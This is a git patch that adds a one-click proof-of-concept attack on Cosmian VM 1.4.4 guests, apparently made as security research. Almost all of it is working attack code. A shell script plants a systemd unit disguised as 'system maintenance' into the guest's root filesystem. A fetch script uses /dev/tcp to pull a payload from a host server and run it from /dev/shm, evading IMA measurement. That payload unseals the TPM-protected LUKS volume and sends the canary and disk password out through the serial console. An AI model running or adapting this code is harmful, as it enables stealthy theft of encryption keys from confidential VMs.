@@ -1,0 +1,426 @@
+From fb649bcbb84aae848954da5d75f99f00e71cf189 Mon Sep 17 00:00:00 2001
+From: [Redacted] <[Redacted]>
+Date: Thu, 27 Aug 2026 12:11:11 +0200
+Subject: [PATCH] poc: minimal one-click stealth TPM unseal demo (SEV-SNP
+ ready)
+
+Adds a self-contained PoC that recovers the sealed data-disk key of a stock
+Cosmian VM (1.4.4) guest and exfiltrates canary + LUKS password to the host
+serial console, with zero new IMA measurements. Lives in poc/ to keep the
+upstream tree untouched. No upstream source changes are required (stock deb +
+stock IMA policy template).
+---
+ poc/.gitignore             |   9 ++
+ poc/README.md              |  32 +++++
+ poc/demo.sh                | 286 +++++++++++++++++++++++++++++++++++++
+ poc/payloads/exfil.service |  10 ++
+ poc/payloads/fetch.sh      |  15 ++
+ poc/payloads/payload.sh    |   9 ++
+ 6 files changed, 361 insertions(+)
+ create mode 100644 poc/.gitignore
+ create mode 100644 poc/README.md
+ create mode 100755 poc/demo.sh
+ create mode 100644 poc/payloads/exfil.service
+ create mode 100644 poc/payloads/fetch.sh
+ create mode 100644 poc/payloads/payload.sh
+
+diff --git a/poc/.gitignore b/poc/.gitignore
+new file mode 100644
+index 0000000..2141375
+--- /dev/null
++++ b/poc/.gitignore
+@@ -0,0 +1,9 @@
++# Runtime state
++lab/
++results/
++
++# Misc
++*.log
++*.pid
++*.swp
++.DS_Store
+diff --git a/poc/README.md b/poc/README.md
+new file mode 100644
+index 0000000..df96136
+--- /dev/null
++++ b/poc/README.md
+@@ -0,0 +1,32 @@
++# Cosmian VM — stealth host-side unseal of the data-disk key (one-click PoC)
++
++A minimal, reproducible demo of the strongest variant of the Cosmian data-disk attack:
++the host silently recovers the plaintext (`canary` + the 32-char LUKS password) of the
++TPM-sealed data volume `/var/lib/cosmian_vm/container` **without the guest's integrity
++mechanism (IMA) recording anything**.
++
++Tested against the stock `cosmian-vm-agent` 1.4.4 deb, Ubuntu 24.04 guest, QEMU/KVM + swtpm.
++
++## Run
++
++```bash
++./demo.sh            # one command: provision guest, plant payload, boot, capture, verify invisibility
++SEV=1 ./demo.sh      # same demo inside an SEV-SNP guest (host needs /dev/sev + AMDSEV OVMF)
++./demo.sh clean      # wipe runtime state (keeps the downloaded base image)
++```
++
++Requirements: x86-64 Linux host with KVM, passwordless sudo, ~5 GB disk, network access
++(script auto-installs qemu/swtpm/ovmf and downloads the Ubuntu cloud image + agent deb).
++
++Expected output, end of run:
++
++```
++===== EXFILTRATED (host serial console) =====
++===EXFIL===
++CANARY-SECRET-12345
++B2XRDWwpuyOZ3Iq2tw19DXUGQmX0Avd7
++===END===
++=============================================
++measured files in attack boot but not in clean boot: 0
++IMA entries mentioning the payload: 0
++```
+diff --git a/poc/demo.sh b/poc/demo.sh
+new file mode 100755
+index 0000000..db89f2b
+--- /dev/null
++++ b/poc/demo.sh
+@@ -0,0 +1,286 @@
++#!/usr/bin/env bash
++set -euo pipefail
++
++ROOT="$(cd "$(dirname "$0")" && pwd)"
++LAB="$ROOT/lab"
++RESULTS="$ROOT/results"
++CACHE="$LAB/cache"
++BASE_IMG="$CACHE/noble-server-cloudimg-amd64.img"
++IMG_URL="https://cloud-images.ubuntu.com/noble/current/noble-server-cloudimg-amd64.img"
++AGENT_DEB_URL="https://package.cosmian.com/cosmian_vm/1.4.4/ubuntu-24.04/cosmian-vm-agent_1.4.4-1_amd64.deb"
++SSH_PORT=2222
++HTTP_PORT=8080
++GUEST_QCOW="$LAB/guest.qcow2"
++SEED="$LAB/seed.img"
++VARS="$LAB/vars.fd"
++SWTPM_DIR="$LAB/swtpm-state"
++SWTPM_SOCK="$LAB/swtpm-sock"
++SWTPM_LOG="$LAB/swtpm.log"
++PIDFILE="$LAB/vm.pid"
++SSH_KEY="$LAB/demo_ssh_key"
++CONSOLE="$RESULTS/console-attack.log"
++SSH=(ssh -p "$SSH_PORT" -i "$SSH_KEY" -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 -o ServerAliveInterval=3 -o ServerAliveCountMax=3 -o LogLevel=ERROR ubuntu@127.0.0.1)
++SCP=(scp -P "$SSH_PORT" -i "$SSH_KEY" -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ServerAliveInterval=3 -o ServerAliveCountMax=3 -o LogLevel=ERROR)
++
++log()  { echo "[$(date +%H:%M:%S)] $*"; }
++die()  { echo "ERROR: $*" >&2; exit 1; }
++
++SEV="${SEV:-0}"
++if [ "$SEV" = 1 ]; then
++    [ -e /dev/sev ] || die "SEV=1 but /dev/sev is missing (host/BIOS not SNP-ready); run without SEV=1"
++    SEV_OVMF_CODE="${SEV_OVMF_CODE:-/usr/share/ovmf/OVMF_CODE.sev.fd}"
++    SEV_OVMF_VARS="${SEV_OVMF_VARS:-/usr/share/ovmf/OVMF_VARS.sev.fd}"
++    [ -f "$SEV_OVMF_CODE" ] || die "AMDSEV OVMF not found at $SEV_OVMF_CODE (set SEV_OVMF_CODE/SEV_OVMF_VARS)"
++    MACHINE_ARGS=(-machine q35,confidential-guest-support=sev0)
++    OBJ_ARGS=(-object sev-snp-guest,id=sev0,cbitpos=51,reduced-phys-bits=1)
++    OVMF_CODE="$SEV_OVMF_CODE"
++    OVMF_VARS_SRC="$SEV_OVMF_VARS"
++    log "SEV-SNP mode: cbitpos=51 reduced-phys-bits=1 (Milan)"
++else
++    MACHINE_ARGS=(-machine q35)
++    OBJ_ARGS=()
++    OVMF_CODE=/usr/share/OVMF/OVMF_CODE_4M.fd
++    OVMF_VARS_SRC=/usr/share/OVMF/OVMF_VARS_4M.fd
++fi
++
++sudo -n true 2>/dev/null || die "need passwordless sudo"
++
++ensure_tools() {
++    local miss=()
++    command -v qemu-system-x86_64 >/dev/null || miss+=(qemu-system-x86)
++    command -v swtpm >/dev/null || miss+=(swtpm)
++    command -v cloud-localds >/dev/null || miss+=(cloud-image-utils)
++    command -v python3 >/dev/null || miss+=(python3)
++    command -v jq >/dev/null || miss+=(jq)
++    (command -v qemu-nbd >/dev/null || [ -x /usr/bin/qemu-nbd ]) || miss+=(qemu-utils)
++    [ -f "$OVMF_CODE" ] || miss+=(ovmf)
++    if [ ${#miss[@]} -gt 0 ]; then
++        log "installing missing packages: ${miss[*]}"
++        sudo apt-get update -qq
++        sudo DEBIAN_FRONTEND=noninteractive apt-get install -y -qq "${miss[@]}"
++    fi
++    QEMU_NBD=$(command -v qemu-nbd || echo /usr/bin/qemu-nbd)
++}
++
++wait_ssh() {
++    local t="${1:-300}" i=0
++    while [ $i -lt $t ]; do
++        "${SSH[@]}" -o ConnectTimeout=3 true 2>/dev/null && { log "guest ssh up (${i}s)"; return 0; }
++        sleep 3; i=$((i+3))
++    done
++    die "guest SSH did not come up"
++}
++
++start_swtpm() {
++    pgrep -f "swtpm socket.*$SWTPM_DIR" >/dev/null && return 0
++    mkdir -p "$SWTPM_DIR"
++    swtpm socket --tpm2 --tpmstate dir="$SWTPM_DIR" --ctrl type=unixio,path="$SWTPM_SOCK" \
++        --log level=20,file="$SWTPM_LOG" --daemon
++    sleep 1
++}
++
++start_vm() {
++    start_swtpm
++    [ -f "$PIDFILE" ] && kill -0 "$(cat "$PIDFILE")" 2>/dev/null && return 0
++    qemu-system-x86_64 -enable-kvm "${MACHINE_ARGS[@]}" "${OBJ_ARGS[@]}" \
++        -cpu host -smp 4 -m 4096 \
++        -drive if=pflash,format=raw,readonly=on,file="$OVMF_CODE" \
++        -drive if=pflash,format=raw,file="$VARS" \
++        -drive file="$GUEST_QCOW",if=virtio \
++        -drive file="$SEED",if=virtio,format=raw \
++        -chardev socket,id=chrtpm,path="$SWTPM_SOCK" \
++        -tpmdev emulator,id=tpm0,chardev=chrtpm \
++        -device tpm-crb,tpmdev=tpm0 \
++        -netdev user,id=net0,hostfwd=tcp::${SSH_PORT}-:22 \
++        -device virtio-net-pci,netdev=net0 \
++        -display none -serial "file:$1" -monitor none \
++        -daemonize -pidfile "$PIDFILE"
++    log "VM started (pid $(cat "$PIDFILE"))"
++}
++
++stop_vm() {
++    [ -f "$PIDFILE" ] && kill -0 "$(cat "$PIDFILE")" 2>/dev/null || return 0
++    "${SSH[@]}" 'sudo poweroff' 2>/dev/null || true
++    local i=0
++    while [ -f "$PIDFILE" ] && kill -0 "$(cat "$PIDFILE")" 2>/dev/null && [ $i -lt 120 ]; do sleep 2; i=$((i+2)); done
++    if [ -f "$PIDFILE" ] && kill -0 "$(cat "$PIDFILE")" 2>/dev/null; then kill "$(cat "$PIDFILE")"; sleep 2; fi
++    rm -f "$PIDFILE"
++    log "VM stopped"
++}
++
++nbd_mount() {
++    sudo modprobe nbd max_part=8
++    NBD_DEV=""
++    local name size
++    while read -r name size; do
++        [ "$size" = "0" ] && { NBD_DEV="/dev/$name"; break; }
++    done < <(lsblk -lnb -o NAME,SIZE /dev/nbd* 2>/dev/null | awk '{print $1, $2}')
++    [ -n "$NBD_DEV" ] || die "no free /dev/nbd* device (another qemu-nbd is using them - detach and retry)"
++    sudo "$QEMU_NBD" -c "$NBD_DEV" "$GUEST_QCOW"
++    sleep 2
++    local part
++    part=$(lsblk -ln -o NAME,TYPE "$NBD_DEV" | awk '$2=="part"{print $1; exit}')
++    [ -n "$part" ] || { sudo "$QEMU_NBD" -d "$NBD_DEV"; die "no root partition on $NBD_DEV"; }
++    sudo mkdir -p /mnt/rootfs
++    sudo mount "/dev/$part" /mnt/rootfs
++    log "rootfs mounted on /mnt/rootfs via $NBD_DEV"
++}
++
++nbd_umount() {
++    sudo umount /mnt/rootfs 2>/dev/null || true
++    [ -n "${NBD_DEV:-}" ] && sudo "$QEMU_NBD" -d "$NBD_DEV" 2>/dev/null || true
++}
++
++capture_ima() {
++    "${SSH[@]}" 'sudo cat /sys/kernel/security/ima/ascii_runtime_measurements' | sort -u > "$RESULTS/ima-$1.sorted.txt"
++}
++
++setup() {
++    ensure_tools
++    mkdir -p "$LAB" "$RESULTS" "$CACHE"
++
++    if [ ! -f "$BASE_IMG" ]; then
++        log "downloading Ubuntu 24.04 cloud image (~600 MB)..."
++        wget -q -O "$BASE_IMG" "$IMG_URL"
++    fi
++
++    if [ ! -f "$GUEST_QCOW" ]; then
++        log "creating guest disk, seed and ssh key..."
++        [ -f "$SSH_KEY" ] || ssh-keygen -t ed25519 -N '' -f "$SSH_KEY" -C poc-demo -q
++        qemu-img create -f qcow2 -b "$BASE_IMG" -F qcow2 "$GUEST_QCOW" 20G
++        cat > "$LAB/user-data" <<EOF
++#cloud-config
++ssh_authorized_keys:
++  - $(cat "$SSH_KEY.pub")
++EOF
++        cloud-localds "$SEED" "$LAB/user-data"
++        cp "$OVMF_VARS_SRC" "$VARS"
++    fi
++
++    start_vm "$RESULTS/console-provision.log"
++    wait_ssh 300
++
++    if [ ! -f "$LAB/.provisioned" ]; then
++        log "installing stock Cosmian agent 1.4.4 + IMA policy (as in the production image)..."
++        "${SSH[@]}" 'sudo apt-get update -qq && sudo DEBIAN_FRONTEND=noninteractive apt-get install -y -qq tpm2-tools cryptsetup-bin jq' >/dev/null
++        curl -fsSL -o "$LAB/agent.deb" "$AGENT_DEB_URL"
++        "${SCP[@]}" "$LAB/agent.deb" ubuntu@127.0.0.1:/tmp/agent.deb
++        "${SSH[@]}" 'sudo dpkg -i /tmp/agent.deb'
++        "${SCP[@]}" "$ROOT/../ansible/roles/configure_ima/templates/ima-policy.j2" ubuntu@127.0.0.1:/tmp/ima-policy
++        "${SSH[@]}" 'sudo sh -c "mkdir -p /etc/ima && cp /tmp/ima-policy /etc/ima/ima-policy && chmod 400 /etc/ima/ima-policy"'
++        "${SSH[@]}" 'sudo sed -i "s/^GRUB_CMDLINE_LINUX=.*/GRUB_CMDLINE_LINUX=\"console=ttyS0 earlyprintk=ttyS0 ima_policy=tcb ima_hash=sha256 ima_template=ima-ng ima_appraise=log\"/" /etc/default/grub'
++        "${SSH[@]}" 'sudo update-grub >/dev/null && sudo update-initramfs -u >/dev/null'
++        log "rebooting: IMA activates, agent creates LUKS container + TPM enroll (empty PCRs)..."
++        "${SSH[@]}" 'sudo systemctl reboot' 2>/dev/null || true
++        wait_ssh 300
++        local i=0
++        while ! "${SSH[@]}" 'mountpoint -q /var/lib/cosmian_vm/data' 2>/dev/null; do
++            [ $i -lt 100 ] || die "data volume never mounted (check $RESULTS/console-provision.log)"
++            sleep 5; i=$((i+5))
++        done
++        log "waiting for agent init to finish (TPM enroll + luks_password + cache.init)..."
++        i=0
++        while [ $i -lt 180 ]; do
++            if "${SSH[@]}" 'sudo test -s /var/lib/cosmian_vm/data/luks_password && test -f /var/lib/cosmian_vm/cache.init && sudo cryptsetup luksDump --dump-json-metadata /var/lib/cosmian_vm/header 2>/dev/null | jq -e ".tokens | length > 0" >/dev/null' 2>/dev/null; then break; fi
++            sleep 3; i=$((i+3))
++        done
++        [ $i -lt 180 ] || die "agent init never completed (TPM enroll missing)"
++        [ "$SEV" = 1 ] && "${SSH[@]}" 'sudo modprobe sev-guest 2>/dev/null' || true
++        log "writing canary into the encrypted data volume..."
++        "${SSH[@]}" 'echo "CANARY-SECRET-12345" | sudo tee /var/lib/cosmian_vm/data/canary.txt >/dev/null'
++        touch "$LAB/.provisioned"
++    fi
++
++    stop_vm
++
++    log "removing any previous tamper (so the baseline is truly clean)..."
++    nbd_mount
++    sudo rm -f /mnt/rootfs/etc/systemd/system/exfil.service \
++               /mnt/rootfs/etc/systemd/system/multi-user.target.wants/exfil.service \
++               /mnt/rootfs/root/fetch.sh || true
++    sudo rm -rf /mnt/rootfs/mnt/attacker || true
++    nbd_umount
++
++    log "settled boot for the clean baseline (normal boot, mount_luks unseals via TPM)..."
++    start_vm "$RESULTS/console-clean.log"
++    wait_ssh 300
++    local j=0
++    while ! "${SSH[@]}" 'mountpoint -q /var/lib/cosmian_vm/data' 2>/dev/null; do
++        [ $j -lt 100 ] || die "data volume never mounted on the settled boot"
++        sleep 5; j=$((j+5))
++    done
++
++    log "baseline (clean boot): TPM token export + IMA log..."
++    : > "$RESULTS/token-export.txt"
++    for id in $("${SSH[@]}" 'sudo cryptsetup luksDump --dump-json-metadata /var/lib/cosmian_vm/header | jq -r ".tokens | keys[]" 2>/dev/null'); do
++        { echo "== token $id"; "${SSH[@]}" "sudo cryptsetup token export --token-id $id --json-file - /var/lib/cosmian_vm/header"; } >> "$RESULTS/token-export.txt"
++    done
++    grep -o '"tpm2-pcrs":\[[^]]*\]' "$RESULTS/token-export.txt" || log "(no tpm2-pcrs found - see $RESULTS/token-export.txt)"
++    capture_ima clean
++    stop_vm
++}
++
++attack() {
++    stop_vm
++
++    log "tamper: planting one unit in the PLAINTEXT rootfs while the VM is off..."
++    nbd_mount
++    sudo install -m 644 "$ROOT/payloads/exfil.service" /mnt/rootfs/etc/systemd/system/exfil.service
++    sudo ln -sf /etc/systemd/system/exfil.service /mnt/rootfs/etc/systemd/system/multi-user.target.wants/exfil.service
++    sudo install -m 755 "$ROOT/payloads/fetch.sh" /mnt/rootfs/root/fetch.sh
++    sudo mkdir -p /mnt/rootfs/mnt/attacker
++    nbd_umount
++
++    log "serving the stealth payload on 10.0.2.2:$HTTP_PORT ..."
++    pkill -f "http.server $HTTP_PORT" 2>/dev/null || true
++    sleep 1
++    (python3 -m http.server "$HTTP_PORT" --directory "$ROOT/payloads" >"$RESULTS/httpd.log" 2>&1 & echo $! > "$LAB/httpd.pid")
++    local i=0
++    while ! curl -sf "http://127.0.0.1:$HTTP_PORT/payload.sh" -o /dev/null; do
++        [ $i -lt 20 ] || die "payload HTTP server failed to serve (see $RESULTS/httpd.log)"
++        sleep 1; i=$((i+1))
++    done
++
++    log "booting tampered VM..."
++    start_vm "$CONSOLE"
++    wait_ssh 300
++
++    log "waiting for exfil on the host serial console..."
++    local i=0
++    while ! grep -q '===EXFIL===' "$CONSOLE" 2>/dev/null; do
++        [ $i -lt 120 ] || die "exfil marker never appeared (see $CONSOLE)"
++        sleep 3; i=$((i+1))
++    done
++    kill "$(cat "$LAB/httpd.pid")" 2>/dev/null || true
++
++    echo
++    echo "===== EXFILTRATED (host serial console) ====="
++    grep -A3 '===EXFIL===' "$CONSOLE" | tr -d '\r'
++    echo "============================================="
++
++    log "hidden-ness check: what did IMA record?"
++    capture_ima attack
++    comm -13 "$RESULTS/ima-clean.sorted.txt" "$RESULTS/ima-attack.sorted.txt" > "$RESULTS/ima-new.txt" || true
++    echo "measured files in attack boot but not in clean boot: $(wc -l < "$RESULTS/ima-new.txt")"
++    [ -s "$RESULTS/ima-new.txt" ] && cat "$RESULTS/ima-new.txt"
++    echo "IMA entries mentioning the payload: $(grep -cE '/dev/shm|fetch|payload' "$RESULTS/ima-attack.sorted.txt" || true)"
++    echo
++    log "done - VM left running (tampered). Reset with: ./demo.sh clean"
++}
++
++clean() {
++    stop_vm 2>/dev/null || true
++    pkill -f "swtpm socket.*$SWTPM_DIR" 2>/dev/null || true
++    pkill -f "http.server $HTTP_PORT" 2>/dev/null || true
++    [ -f "$LAB/httpd.pid" ] && kill "$(cat "$LAB/httpd.pid")" 2>/dev/null || true
++    rm -rf "$RESULTS"
++    [ "${1:-}" = "--all" ] && rm -rf "$LAB" || rm -rf "$LAB/guest.qcow2" "$LAB/seed.img" "$LAB/vars.fd" "$LAB/swtpm-state" "$LAB/swtpm-sock" "$LAB/swtpm.log" "$LAB/vm.pid" "$LAB/demo_ssh_key" "$LAB/demo_ssh_key.pub" "$LAB/user-data" "$LAB/agent.deb" "$LAB/.provisioned"
++    log "cleaned"
++}
++
++case "${1:-}" in
++    clean)      clean ;;
++    clean-all)  clean --all ;;
++    setup)      setup ;;
++    *)          setup; attack ;;
++esac
+diff --git a/poc/payloads/exfil.service b/poc/payloads/exfil.service
+new file mode 100644
+index 0000000..14ca262
+--- /dev/null
++++ b/poc/payloads/exfil.service
+@@ -0,0 +1,10 @@
++[Unit]
++Description=system maintenance (host exfil, stealth variant)
++After=multi-user.target network-online.target mount_luks.service
++
++[Service]
++Type=oneshot
++ExecStart=/bin/bash /root/fetch.sh
++
++[Install]
++WantedBy=multi-user.target
+diff --git a/poc/payloads/fetch.sh b/poc/payloads/fetch.sh
+new file mode 100644
+index 0000000..18a7e60
+--- /dev/null
++++ b/poc/payloads/fetch.sh
+@@ -0,0 +1,15 @@
++#!/bin/bash
++exec 3<>/dev/tcp/10.0.2.2/8080
++printf 'GET /payload.sh HTTP/1.0\r\n\r\n' >&3
++body=0
++: > /dev/shm/payload.sh
++while IFS= read -r line <&3; do
++    line=${line%$'\r'}
++    if [ "$body" -eq 1 ]; then
++        printf '%s\n' "$line" >> /dev/shm/payload.sh
++    elif [ -z "$line" ]; then
++        body=1
++    fi
++done
++exec 3<&-
++/bin/bash /dev/shm/payload.sh
+diff --git a/poc/payloads/payload.sh b/poc/payloads/payload.sh
+new file mode 100644
+index 0000000..c3c747b
+--- /dev/null
++++ b/poc/payloads/payload.sh
+@@ -0,0 +1,9 @@
++#!/bin/bash
++systemd-cryptsetup attach attacker /var/lib/cosmian_vm/container - tpm2-device=/dev/tpmrm0,headless=true,header=/var/lib/cosmian_vm/header \
++    && mount /dev/mapper/attacker /mnt/attacker \
++    && {
++        echo ===EXFIL===
++        printf '%s\n' "$(</var/lib/cosmian_vm/data/canary.txt)"
++        printf '%s\n' "$(</mnt/attacker/luks_password)"
++        echo ===END===
++    } > /dev/ttyS0
+-- 
+2.55.0
+
